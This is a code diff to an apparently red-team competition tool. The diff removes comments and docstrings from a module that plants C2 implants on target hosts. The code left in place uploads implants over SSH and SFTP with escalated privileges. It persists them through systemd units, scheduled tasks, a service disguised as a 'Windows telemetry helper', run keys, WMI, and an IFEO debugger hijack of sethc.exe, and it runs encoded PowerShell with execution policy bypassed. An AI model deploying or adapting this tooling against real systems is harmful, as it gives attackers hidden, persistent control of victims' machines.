@@ -1,5 +1,3 @@
-"""Planting the C2 channel on a box from the comp-prep payload manifest, and reading back the evidence."""
-
 import json
 import os
 import tempfile
@@ -12,8 +10,6 @@ from . import FakeMythic  # noqa: F401
 
 MANIFEST_REL = Path("red/payloads/manifest.json")
 
-# A launcher starts the agent now; a redundancy revives it after a kill.
-# Surfaces that do both appear in both tuples.
 WINDOWS_LAUNCHERS = ("task_onstart", "task_onlogon", "task_daily", "service",
                      "wmi", "run_key", "startup", "active_setup")
 WINDOWS_REDUNDANCY = ("run_key", "startup", "ifeo", "active_setup", "wmi")
@@ -39,11 +35,6 @@ def entry_name(entry, box_id):
 
 
 def manifest_entries(manifest, box_id, transport=None):
-    """All comp-prep payloads for one box, optionally one transport.
-
-    Sliver keys the manifest by build name (`<box>-<transport>`); the Mythic
-    matrix keys it `<box>:<transport>`. Accept both.
-    """
     boxes = (manifest or {}).get("boxes") or {}
     out = []
     for key, entry in boxes.items():
@@ -151,8 +142,6 @@ class Planter:
         return {"ok": ok, "callback_seen": callback_seen, "box": box_id,
                 "os": os_name, "transport": installed[0]["transport"] if installed else None,
                 "detail": detail, "unit": installed[0].get("unit") if installed else None,
-                # Per transport: a full spread installs one unit each, and the silent one is
-                # the one worth reading.
                 "units": {o["transport"]: o.get("unit") for o in installed if o.get("unit")},
                 "paths": paths, "undo": undos, "mechanisms": mechanisms,
                 "coverage": {name: bool(seen.get(name)) for name in names},
@@ -179,7 +168,6 @@ class Planter:
         remote = f"/usr/local/lib/{names_drawn['stem']}/{box_id}{tag}"
         unit_path = f"/etc/systemd/system/{unit}"
         if suffix:
-            # Remove any existing unit for this transport before planting a new one (e.g. WG wg0 conflicts).
             rc, out, _err = self.ctx.ssh.ssh(
                 ip, fh["user"], fh.get("password") or "",
                 "systemctl list-units --all --no-legend --type=service | "
@@ -193,8 +181,7 @@ class Planter:
                 self.ctx.ssh.ssh(ip, fh["user"], fh.get("password") or "",
                                  root_cmd(root_cmd_cleanup, fh), timeout=120,
                                  key_path=fh.get("key_path"))
-        # Every privileged step rides the escalation the seed proved (or a root
-        # foothold); a sudo refusal means the label was wrong, never a retry without it.
+        # Every privileged step rides the escalation the seed proved (or a root foothold); a sudo refusal means the label was wrong, never a retry without it.
         label = fh.get("escalation") or fh.get("kind") or "?"
         rc, _out, err = self.ctx.ssh.ssh(ip, fh["user"], fh.get("password") or "",
                                         f"mkdir -p {stage}", timeout=60,
@@ -214,8 +201,6 @@ class Planter:
             self.ctx.ssh.sftp_put(ip, fh["user"], fh.get("password") or "", str(local),
                                   f"{stage}/{box_id}{tag}", mode=0o755,
                                   key_path=fh.get("key_path"))
-            # The unit rides sftp like the payload: a heredoc cannot repeat a
-            # non-sudo command through an escape label.
             with tempfile.NamedTemporaryFile("w", encoding="utf-8") as staged_unit:
                 staged_unit.write(unit_text)
                 staged_unit.flush()
@@ -360,8 +345,7 @@ class Planter:
         for mechanism in [launcher] + redundant:
             names_i = drawn
             if full_spread:
-                # Fresh drawn names per surface: task triggers sharing one name
-                # would overwrite; the stem stays so all point at one payload.
+                # Fresh drawn names per surface: task triggers sharing one name would overwrite; the stem stays so all point at one payload.
                 names_i = dict(names.windows_names(self.ctx.world, rng=rng,
                                                    mode=names.mode_from_cfg(self.ctx.cfg)),
                                stem=drawn["stem"])
@@ -370,8 +354,6 @@ class Planter:
             notes.append(f"{mechanism}: {spec['detail']}")
             undo.extend(spec["undo"])
             artifacts.extend(spec["paths"])
-        # The launcher may be passive (logon trigger, WMI timer): start the
-        # agent once so the channel is live inside this seed window.
         alive = self._win_process_running(ip, fh, Path(staged).name)
         if not alive:
             self._start_detached(ip, fh, remote)
@@ -390,7 +372,6 @@ class Planter:
                 "check_cmd": f'tasklist /FI "IMAGENAME eq {Path(staged).name}"'}
 
     def _put(self, ip, fh, local, remote, mode=None, attempts=2):
-        """A 40-50MB implant over Windows OpenSSH occasionally drops one SFTP put."""
         for attempt in range(attempts):
             try:
                 self.ctx.ssh.sftp_put(ip, fh["user"], fh.get("password") or "",
@@ -403,7 +384,6 @@ class Planter:
                 time.sleep(3)
 
     def _win_ps(self, ip, fh, body, timeout=120):
-        """-EncodedCommand is one token: cmd /c quoting silently lost embedded reg/WMI values."""
         import base64
         blob = base64.b64encode(body.encode("utf-16-le")).decode()
         return self._win(ip, fh, f"powershell -NoProfile -ExecutionPolicy Bypass "
@@ -414,7 +394,6 @@ class Planter:
                                 timeout=timeout, key_path=fh.get("key_path"))
 
     def _start_detached(self, ip, fh, remote):
-        """Windows sshd kills its child tree when the session closes; Win32_Process.Create spawns detached under the WMI service."""
         q = '"'
         body = ("Invoke-CimMethod -ClassName Win32_Process -MethodName Create "
                 "-Arguments @{CommandLine='" + q + remote + q + "'} | "
@@ -436,8 +415,6 @@ class Planter:
     def _mech_task(self, ip, fh, drawn, remote, guard=None, *, trigger,
                    mo=None, st=None):
         task = drawn["task"]
-        # The task runs a guard stub, not a bare /TR: every re-registration would
-        # stack another agent copy, and schtasks mangles an inline piped /TR.
         stub = remote.rsplit("\\", 1)[0] + "\\" + task.replace(" ", "") + "-run.cmd"
         body = guard[len("cmd /c "):] if guard else f'start "" /b "{remote}"'
         self._win_ps(ip, fh, f"Set-Content -LiteralPath '{stub}' -Value '{body}' "
@@ -466,8 +443,6 @@ class Planter:
                                mo="60", st=f"00:{minute:02d}")
 
     def _mech_service(self, ip, fh, drawn, remote, guard):
-        # A console agent cannot be an SCM service (1053), so the service wraps
-        # the detached launcher; `sc failure` restarts it if it stops.
         svc = drawn["service"]
         script = (f'sc create "{svc}" binPath= "{guard}" '
                   f'start= auto && sc description "{svc}" "Windows telemetry helper" && '
@@ -525,7 +500,6 @@ class Planter:
                 "undo": [f'Remove-Item -Path \'{cmd}\' -Force']}
 
     def _mech_ifeo(self, ip, fh, drawn, remote, guard):
-        # IFEO debugger on sethc.exe: starts as SYSTEM at the logon screen.
         target = "sethc.exe"
         key = (f"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Image File "
                f"Execution Options\\{target}")
@@ -554,7 +528,6 @@ class Planter:
                 "undo": [f'reg delete "{key}" /f']}
 
     def channels_up(self, box_id, transport=None):
-        """True when every plantable payload for this box already has a fresh callback."""
         entries = [entry for entry in manifest_entries(self.manifest, box_id, transport)
                    if entry.get("plant", True)]
         if not entries or self.ctx.c2 is None:
@@ -568,12 +541,10 @@ class Planter:
         return True
 
     def wait_for_callback(self, box_id, *, wait_sec=45, poll_interval=5):
-        """tavern/mythic keep callback rows after the agent dies; only a fresh row counts."""
         return self.wait_for_callbacks([box_id], wait_sec=wait_sec,
                                        poll_interval=poll_interval).get(box_id, False)
 
     def wait_for_callbacks(self, names, *, wait_sec=45, poll_interval=5):
-        """Poll every planted name at once: a channel is proven by its own fresh row."""
         pending = list(dict.fromkeys(names))
         seen = {name: False for name in pending}
         if self.ctx.c2 is None or not pending:
